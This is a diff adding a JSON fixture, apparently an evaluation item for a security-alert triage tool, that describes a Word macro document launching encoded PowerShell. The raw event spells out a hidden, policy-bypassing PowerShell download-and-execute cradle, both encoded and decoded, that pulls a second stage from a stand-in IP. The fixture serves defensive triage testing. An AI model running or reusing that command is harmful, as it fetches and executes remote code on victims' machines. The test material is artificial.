@@ -1,0 +1,52 @@
+{
+  "schema": "1triage.eval-alert/v1",
+  "id": "eval-018",
+  "time": "2026-01-13T14:27:31Z",
+  "source": {
+    "siem": "wazuh",
+    "product": "sysmon",
+    "rule": "Office application spawned encoded PowerShell",
+    "rule_id": "100556",
+    "description": "Microsoft Office process launched powershell.exe with an encoded command line, typical of malicious document execution.",
+    "url": "https://wazuh.example.com/app/alerts/eval-018"
+  },
+  "severity_original": "high",
+  "entities": {
+    "host": "ws-0207.corp.example.com",
+    "host_ip": "10.20.4.87",
+    "user": "a.smith",
+    "process": "powershell.exe",
+    "parent_process": "WINWORD.EXE",
+    "hash": "94eaa23e3f82adec3cfb94b4a63a701e7bdef951334d7ba7727b645b5bbe4b8a"
+  },
+  "mitre": [
+    {"tactic": "execution", "technique": "T1204.002", "technique_name": "Malicious File"},
+    {"tactic": "execution", "technique": "T1059.001", "technique_name": "PowerShell"}
+  ],
+  "summary": "WINWORD.EXE spawned powershell.exe -enc with a 2.1 KB base64 command on ws-0207 seconds after a.smith opened 'Invoice_2026-01.docm' received by external email; the command downloads a second stage from a hosting-provider IP.",
+  "raw": {
+    "event_id": 1,
+    "channel": "Microsoft-Windows-Sysmon/Operational",
+    "computer": "ws-0207.corp.example.com",
+    "UtcTime": "2026-01-13 14:27:31.006",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -w hidden -ep bypass -enc aQBlAHgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkAMwAvAHAAcgBvAGYAaQBsAGUALgBwAHMAMQAnACkA",
+    "CommandLineDecoded": "iex (New-Object Net.WebClient).DownloadString('http://198.51.100.93/profile.ps1')",
+    "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "User": "CORP\\a.smith",
+    "document": {
+      "name": "Invoice_2026-01.docm",
+      "hash_sha256": "94eaa23e3f82adec3cfb94b4a63a701e7bdef951334d7ba7727b645b5bbe4b8a",
+      "origin": "email attachment, sender ap-ar@example.net, received 2026-01-13T14:21:55Z, external sender not in contacts",
+      "motw": true
+    },
+    "network_events": [
+      {"time": "2026-01-13T14:27:34Z", "dest": "198.51.100.93:80", "path": "/profile.ps1", "result": "200, 84 KB response"}
+    ]
+  },
+  "enrichment": [
+    {"source": "virustotal", "entity": "94eaa23e3f82adec3cfb94b4a63a701e7bdef951334d7ba7727b645b5bbe4b8a", "key": "detections", "value": "29/63 (malicious document, dropper)", "confidence": 0.95, "observed_at": "2026-01-13T14:28:00Z"},
+    {"source": "abuseipdb", "entity": "198.51.100.93", "key": "abuse_confidence", "value": 87, "confidence": 1.0, "observed_at": "2026-01-13T14:28:00Z"},
+    {"source": "1triage", "entity": "sender:ap-ar@example.net", "key": "org_prevalence", "value": "first email from this sender/domain to the org", "confidence": 1.0, "observed_at": "2026-01-13T14:28:00Z"}
+  ]
+}
